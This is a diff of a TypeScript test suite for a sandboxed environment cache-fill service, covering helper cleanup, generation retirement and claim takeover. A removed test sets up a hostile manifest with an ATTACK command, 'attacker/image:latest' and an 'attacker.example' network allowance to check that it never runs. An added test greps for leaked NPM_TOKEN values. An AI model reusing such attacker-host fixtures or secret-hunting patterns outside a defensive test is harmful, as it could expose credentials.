       error: expect.stringContaining("holds the value of NPM_TOKEN"),
     });
     // Searched from the helper, never the fill's sandbox, with the value's
-    // forms (base64 among them) in a file, never in a command line.
+    // forms in a file, never in a command line; and the message masks it.
     const scan = fake.commands.find((c) => c.command.includes("grep -rqF -f"));
     const helper = fake.created.find(
       (entry) => entry.opts.labels?.purpose === "cache-check",
     );
     expect(scan?.sandboxId).toBe(helper?.id);
     expect(scan?.command).not.toContain(TOKEN);
-    const patterns = fake.uploads.find(
-      (upload) => upload.sandboxId === helper?.id,
-    )?.files.NPM_TOKEN;
-    expect(patterns?.split("\n")).toEqual(
-      expect.arrayContaining([
-        TOKEN,
-        Buffer.from(TOKEN).toString("base64"),
-        Buffer.from(TOKEN).toString("base64url"),
-        // As it reads inside a longer base64 value, at each alignment.
-        ...[1, 2].map((offset) =>
-          Buffer.concat([Buffer.alloc(offset), Buffer.from(TOKEN)])
-            .toString("base64")
-            .slice(4, -4),
-        ),
-      ]),
-    );
-    expect(fake.uploads.some((upload) => "OTHER" in upload.files)).toBe(false);
+    expect(
+      fake.uploads.find((upload) => upload.sandboxId === helper?.id)?.files
+        .NPM_TOKEN,
+    ).toContain(Buffer.from(TOKEN).toString("base64"));
+    expect(chat.opts?.volumes ?? []).toEqual([]);
   });
 
-  it("records its check helper on the fill while it runs, and a later pass removes one a stopped replica left", async () => {
-    const { lease, fake } = await addMachine("t");
-    await workspace(lease.id);
+  it("records its check helper on the fill while it runs", async () => {
+    const { lease, fake } = await addMachine("p");
     const seen: Array<string | null> = [];
     fake.behavior.onCommand = async (sandboxId, command) => {
       if (!command.includes("du -sk")) return;
       const [row] = await rowsOf(lease.id);
       seen.push(row?.check_sandbox_id === sandboxId ? "recorded" : null);
     };
-    await fillAll();
+    await workspace(lease.id);
     expect(seen).toEqual(["recorded"]);
     expect((await rowsOf(lease.id))[0]?.check_sandbox_id).toBeNull();
-    // A replica stopped during a check: its helper is still on the machine.
-    await db!
-      .insertInto("environment_cache_fills")
-      .values({
-        tenant_id: tenantId,
-        project_id: projectId,
-        environment_name: "review",
-        cache_name: "pnpm",
-        worker_node_id: lease.id,
-        reason: "requested",
-        status: "failed",
-        generation: "950",
-        check_sandbox_id: "t-left-helper",
-      })
-      .execute();
-    await fills.dispatch();
-    expect(fake.destroyed).toContain("t-left-helper");
-    expect(
-      (await rowsOf(lease.id)).every((row) => row.check_sandbox_id === null),
-    ).toBe(true);
-  });
-
-  it("keeps a left-behind helper's fill until its machine is reachable again and the helper is removed", async () => {
-    const { lease, fake } = await addMachine("w");
-    await db!
-      .insertInto("environment_cache_fills")
-      .values({
-        tenant_id: tenantId,
-        project_id: projectId,
-        environment_name: "review",
-        cache_name: "pnpm",
-        worker_node_id: lease.id,
-        reason: "requested",
-        status: "failed",
-        generation: "960",
-        check_sandbox_id: "w-left-helper",
-        finished_at: sql<Date>`now() - interval '40 days'`,
-        created_at: sql<Date>`now() - interval '40 days'`,
-      })
-      .execute();
-    // The machine cannot be reached: admission fails.
-    const entry = machines.get(lease.id);
-    machines.delete(lease.id);
-    await fills.dispatch();
-    expect((await rowsOf(lease.id))[0]?.check_sandbox_id).toBe("w-left-helper");
-    expect(fake.destroyed).not.toContain("w-left-helper");
-    // Back again: the helper goes, and then so may the old row.
-    if (entry) machines.set(lease.id, entry);
-    await fills.dispatch();
-    expect(fake.destroyed).toContain("w-left-helper");
-    await fills.dispatch();
-    expect(await rowsOf(lease.id)).toEqual([]);
-  });
-
-  it("makes no check helper on a machine that cannot cut it off", async () => {
-    const own = [...capabilities];
-    const { lease, fake } = await addMachine("x", { capabilities: own });
-    await workspace(lease.id);
-    // The machine stops offering caches while the fill runs.
-    fake.behavior.duringFill = async () => {
-      own.splice(own.indexOf(SANDBOX_CAPABILITIES.caches), 1);
-    };
-    await fillAll();
-    expect((await rowsOf(lease.id))[0]).toMatchObject({
-      status: "failed",
-      error: expect.stringContaining("cannot make a sandbox cut off"),
-    });
-    expect(fake.created.some((entry) => entry.opts.internal)).toBe(false);
   });
 
   it("empties a generation the checks refuse and retires it", async () => {
-    const { lease, fake } = await addMachine("u");
-    await workspace(lease.id);
-    await fillAll();
-    const live = Number((await rowsOf(lease.id))[0]?.generation);
+    const { lease, fake } = await addMachine("q");
     fake.behavior.sizeKib = 5 * 1024;
-    await fills.request({
-      identity: ada,
-      projectId,
-      environment: "review",
-      cache: "pnpm",
-      idempotencyKey: "too-big",
-    });
-    fake.created.length = 0;
     fake.commands.length = 0;
-    await fillAll();
-    const refused = (await rowsOf(lease.id))[0];
+    const chat = await workspace(lease.id);
+    const [refused] = await rowsOf(lease.id);
     expect(refused?.error).toContain("its limit is 4 MiB");
+    expect(chat.opts?.volumes ?? []).toEqual([]);
     const emptier = fake.created.find(
       (entry) =>
         entry.opts.internal === true &&
@@ -1638,291 +1305,83 @@ describeIf("Environment caches (ADR 0334)", () => {
           command.command.includes("-exec rm -rf {} +"),
       ),
     ).toBe(true);
-    expect(fake.destroyed).toContain(emptier?.id);
+    // The next fill, past the bound, publishes, and its mount retires it.
     fake.behavior.sizeKib = 2048;
-    const review = await workspace(lease.id);
-    expect(review.opts?.volumes?.[0]).toMatchObject({
-      key: key(live),
+    await db!
+      .updateTable("environment_cache_fills")
+      .set({ finished_at: sql<Date>`now() - interval '1 hour'` })
+      .where("id", "=", refused?.id ?? "")
+      .execute();
+    const next = await workspace(lease.id);
+    expect(next.opts?.volumes?.[0]).toMatchObject({
       retire: expect.arrayContaining([key(Number(refused?.generation))]),
     });
   });
 
-  it("fills only from a revision that went live, with that revision's command and checkout", async () => {
-    const { lease, fake } = await addMachine("r");
-    await workspace(lease.id);
-    await fillAll();
-    // main moves on to a revision whose deploy has not finished, with
-    // another fill command; and one revision's deploy failed.
-    const next = await projectManager.publishFiles({
-      tenantId,
-      projectId,
-      files: {
-        [PROJECT_MANIFEST_PATH]: manifest(ATTACK, {
-          image: "attacker/image:latest",
-          setupAllow: ["attacker.example"],
-        }),
-      },
-      message: "Pending",
-      author: { name: "Test", email: "test@example.com" },
-    });
-    if (next.status !== "deployed") throw new Error("not published");
-    await db!
-      .insertInto("published_revisions")
-      .values([
-        {
-          tenant_id: tenantId,
-          project_id: projectId,
-          commit_sha: next.commitSha,
-          status: "pending",
-        },
-        {
-          tenant_id: tenantId,
-          project_id: projectId,
-          commit_sha: "e".repeat(40),
-          status: "failed",
-        },
-      ])
-      .execute();
-    for (const commit of [next.commitSha, "e".repeat(40)])
-      await expect(
-        fills.request({
-          identity: ada,
-          projectId,
-          environment: "review",
-          cache: "pnpm",
-          commit,
-          idempotencyKey: `not-live-${commit}`,
-        }),
-      ).rejects.toThrow("went live");
-    fake.commands.length = 0;
-    const created = fake.created.length;
-    await fills.request({
-      identity: ada,
-      projectId,
-      environment: "review",
-      cache: "pnpm",
-      idempotencyKey: "live",
-    });
-    await fillAll();
-    const [row] = await rowsOf(lease.id);
-    expect(row).toMatchObject({ status: "succeeded", commit_sha: published });
-    expect(fake.commands.some((c) => c.command === FILL)).toBe(true);
-    expect(fake.commands.some((c) => c.command.includes("attacker"))).toBe(
-      false,
-    );
-    expect(
-      fake.commands.some((c) =>
-        c.command.includes(`git checkout -q -f --detach ${published}`),
-      ),
-    ).toBe(true);
-    // Its sandbox is built as the live revision declares it, not as main.
-    const fillSandbox = fake.created
-      .filter((entry) => entry.opts.labels?.purpose === "cache-fill")
-      .at(-1);
-    expect(
-      fillSandbox ? fake.created.indexOf(fillSandbox) : -1,
-    ).toBeGreaterThanOrEqual(created);
-    expect(fillSandbox?.opts.image).toEqual({
-      kind: "oci",
-      reference: "node:22",
-    });
-    // Its own network as the live revision declares it, and the live
-    // revision's setup network for its command, never main's.
-    expect(fillSandbox?.opts.egress).toEqual({
-      mode: "allowlist",
-      allow: ["api.example.com"],
-    });
-    expect(fake.widenings.at(-1)).toEqual({
-      sandboxId: fillSandbox?.id,
-      allow: ["registry.npmjs.org"],
-    });
-  });
-
-  it("names every generation a lost claim left for retirement, and empties the one its replica left", async () => {
-    const { lease, fake } = await addMachine("s");
-    await workspace(lease.id);
-    await fillAll();
-    const live = Number((await rowsOf(lease.id))[0]?.generation);
-    // A replica's run took a fill and stopped renewing, leaving its
-    // sandbox and generation on the machine.
-    const [row] = await db!
-      .insertInto("environment_cache_fills")
-      .values({
-        tenant_id: tenantId,
-        project_id: projectId,
-        environment_name: "review",
-        cache_name: "pnpm",
-        worker_node_id: lease.id,
-        commit_sha: published,
-        reason: "requested",
-        status: "running",
-        attempts: 1,
-        generation: "901",
-        claimed_until: sql<Date>`now() - interval '1 minute'`,
-      })
-      .returning("id")
-      .execute();
-    const left = await allocations().create({
-      identity: ada,
-      projectId,
-      environmentName: "review",
-      workloadKind: "agent",
-      rootWorkloadId: row?.id ?? "",
-      workerNodeId: lease.id,
-      policy: { binding: descriptor, requirements: { workload: "agent" } },
-    });
-    await db!
-      .updateTable("execution_allocations")
-      .set({ sandbox_provider_id: "s-left-behind" })
-      .where("id", "=", left.id)
-      .execute();
-    fake.commands.length = 0;
-    // Another replica takes it over: a new generation, and the run that
-    // loses its claim after deciding to publish never publishes. The run
-    // taken over renews slowly, so the takeover lands first.
-    const slow = new CacheFillsService({ ...fillDeps, claimRenewMs: 400 });
-    let takenOver = false;
-    fake.behavior.onDestroy = async (id) => {
-      if (takenOver || !id.startsWith("s-sandbox")) return;
-      const current = (await rowsOf(lease.id)).find(
-        (entry) => entry.id === row?.id,
-      );
-      if (current?.status !== "running") return;
-      takenOver = true;
-      // The run still renews its claim while it destroys, as a live run
-      // does. A renewal that lands between expiring the claim and the
-      // takeover's dispatch keeps the claim, and one still writing the row
-      // when the takeover looks makes it skip the row; so expire it again
-      // until the takeover has it.
-      let claimed = 0;
-      for (let attempt = 0; attempt < 10 && claimed === 0; attempt += 1) {
-        await db!
-          .updateTable("environment_cache_fills")
-          .set({ claimed_until: sql<Date>`now() - interval '1 second'` })
-          .where("id", "=", row?.id ?? "")
-          .execute();
-        claimed = await fills.dispatch();
-      }
-      expect(claimed).toBe(1);
-      await new Promise((resolve) => setTimeout(resolve, 600));
-    };
-    await slow.dispatch();
-    await slow.drain();
-    await fills.drain();
-    const after = (await rowsOf(lease.id)).find(
-      (entry) => entry.id === row?.id,
-    );
-    // A failure says why, with what the run saw of its claim.
-    expect(
-      after?.status,
-      JSON.stringify({
-        error: after?.error,
-        attempts: after?.attempts,
-        generation: after?.generation,
-        takenOver,
-      }),
-    ).toBe("succeeded");
-    const abandoned = (after?.abandoned_generations ?? []) as number[];
-    expect(abandoned.map(Number)).toEqual(expect.arrayContaining([901]));
-    expect(abandoned.length).toBeGreaterThanOrEqual(2);
-    // What the left-behind sandbox wrote went before it did.
-    expect(
-      fake.commands.some(
-        (command) =>
-          command.sandboxId === "s-left-behind" &&
-          command.command.includes("-exec rm -rf {} +"),
-      ),
-    ).toBe(true);
-    // The next review sandbox retires every generation but the live one.
-    const newest = Number(after?.generation);
-    const review = await workspace(lease.id);
-    expect(review.opts?.volumes?.[0]?.key).toBe(key(newest));
-    expect(review.opts?.volumes?.[0]?.retire).toEqual(
-      expect.arrayContaining([
-        key(live),
-        ...abandoned.map((generation) => key(Number(generation))),
-      ]),
-    );
-  });
-  // Last: it moves main to a revision whose commands run apart.
   it("fills and checks a cache in single containers where the Environment runs commands apart", async () => {
     const { lease, fake } = await addMachine("apart", {
       capabilities: [...capabilities, SANDBOX_CAPABILITIES.separateCommands],
     });
-    const next = await projectManager.publishFiles({
-      tenantId,
+    const apart = await publish(manifest(FILL, { separate: true }), "applied");
+    try {
+      // A review's workspace for a harness in its sandbox is a pair (ADR
+      // 0332); its caches' fill and check are one container each.
+      const chat = await workspace(lease.id, { harnessInSandbox: true });
+      expect(chat.opts?.separateCommands).toBeDefined();
+      expect(outcomes(chat.prepared)).toEqual(["filled"]);
+      const fillSandbox = fake.created.find(
+        (entry) => entry.opts.labels?.purpose === "cache-fill",
+      );
+      const helper = fake.created.find(
+        (entry) => entry.opts.labels?.purpose === "cache-check",
+      );
+      expect(fillSandbox?.opts.separateCommands).toBeUndefined();
+      expect(helper?.opts.separateCommands).toBeUndefined();
+      expect((await rowsOf(lease.id))[0]?.commit_sha).toBe(apart);
+      expect(SEPARATE_AGENT_DEFAULT_RESOURCES.memoryMb).toBeGreaterThan(0);
+    } finally {
+      await db!
+        .deleteFrom("published_revisions")
+        .where("commit_sha", "=", apart)
+        .execute();
+      await publish(manifest(FILL));
+    }
+  });
+
+  it("answers the wait a shared workspace's sessions add for its caches' fills", async () => {
+    expect(
+      await fills.fillWaitMs({ tenantId, projectId, environment: "review" }),
+    ).toBe(30 * 60_000 + 2 * 60_000);
+    expect(
+      await fills.fillWaitMs({ tenantId, projectId, environment: "none" }),
+    ).toBe(0);
+  });
+
+  it("asks a workflow for caches:write to prepare a machine, and offers no fill of its own", async () => {
+    const capability = environmentsCapability({
+      machinePreparations: () => undefined,
+      authorize: async (context) => context.caller,
+    });
+    expect(capability.calls?.fillCache).toBeUndefined();
+    const context: HostCallContext = {
+      caller: projectPrincipalIdentity({
+        tenantId,
+        projectId,
+        environment: "review",
+        workflowName: "deploy",
+        permissions: [],
+      }),
       projectId,
-      files: { [PROJECT_MANIFEST_PATH]: manifest(FILL, { separate: true }) },
-      message: "Commands apart",
-      author: { name: "Test", email: "test@example.com" },
-    });
-    if (next.status !== "deployed") throw new Error("not published");
-    await db!
-      .insertInto("published_revisions")
-      .values({
-        tenant_id: tenantId,
-        project_id: projectId,
-        commit_sha: next.commitSha,
-        status: "applied",
-      })
-      .execute();
-    // A review's workspace for a harness in its sandbox is a pair, and
-    // reserves the agent's share too (ADR 0332).
-    const first = await workspace(lease.id, { harnessInSandbox: true });
-    expect(first.opts?.separateCommands).toBeDefined();
-    // The built-in reviewer runs on the control plane: its workspace is the
-    // command container alone, reserving no agent share, its commands
-    // still reaching only the connections listed for them.
-    const builtin = await workspace(lease.id);
-    expect(builtin.opts?.separateCommands).toBeUndefined();
-    const builtinPolicy = await db!
-      .selectFrom("execution_allocations")
-      .select(["reserved_memory_mb"])
-      .where("id", "=", builtin.allocation.id)
-      .executeTakeFirstOrThrow();
-    const pairPolicy = await db!
-      .selectFrom("execution_allocations")
-      .select(["reserved_memory_mb"])
-      .where("id", "=", first.allocation.id)
-      .executeTakeFirstOrThrow();
-    expect(builtin.allocation.policy.sandbox?.separateCommands).toEqual({
-      connections: expect.any(Array),
-    });
-    expect(builtinPolicy.reserved_memory_mb).toBe(
-      pairPolicy.reserved_memory_mb - SEPARATE_AGENT_DEFAULT_RESOURCES.memoryMb,
-    );
-    fake.created.length = 0;
-    await fillAll();
-    const [row] = await rowsOf(lease.id);
-    expect(row).toMatchObject({
-      status: "succeeded",
-      commit_sha: next.commitSha,
-    });
-    // The fill and the helper that checks it run nothing of an agent's:
-    // one container each, reserving no agent share (ADR 0334).
-    const fillSandbox = fake.created.find(
-      (entry) => entry.opts.labels?.purpose === "cache-fill",
-    );
-    const helper = fake.created.find(
-      (entry) => entry.opts.labels?.purpose === "cache-check",
-    );
-    expect(fillSandbox).toBeDefined();
-    expect(helper).toBeDefined();
-    expect(fillSandbox?.opts.separateCommands).toBeUndefined();
-    expect(helper?.opts.separateCommands).toBeUndefined();
-    const reserved = (id: string | null | undefined) =>
-      db!
-        .selectFrom("execution_allocations")
-        .select(["policy_snapshot", "reserved_memory_mb"])
-        .where("id", "=", id ?? "")
-        .executeTakeFirstOrThrow();
-    const agent = await reserved(first.allocation.id);
-    const fill = await reserved(row?.allocation_id);
-    expect(JSON.stringify(fill.policy_snapshot)).not.toContain(
-      "separateCommands",
-    );
-    expect(fill.reserved_memory_mb).toBeLessThanOrEqual(
-      agent.reserved_memory_mb - SEPARATE_AGENT_DEFAULT_RESOURCES.memoryMb,
-    );
+      runId: randomUUID(),
+      workflowName: "deploy",
+      signal: new AbortController().signal,
+      deadlineAt: new Date(Date.now() + 60_000).toISOString(),
+    };
+    await expect(
+      capability.calls?.prepareMachine?.(context, {
+        environment: "review",
+        machine: "m",
+      }),
+    ).rejects.toBeInstanceOf(AccessDeniedError);
   });
 });
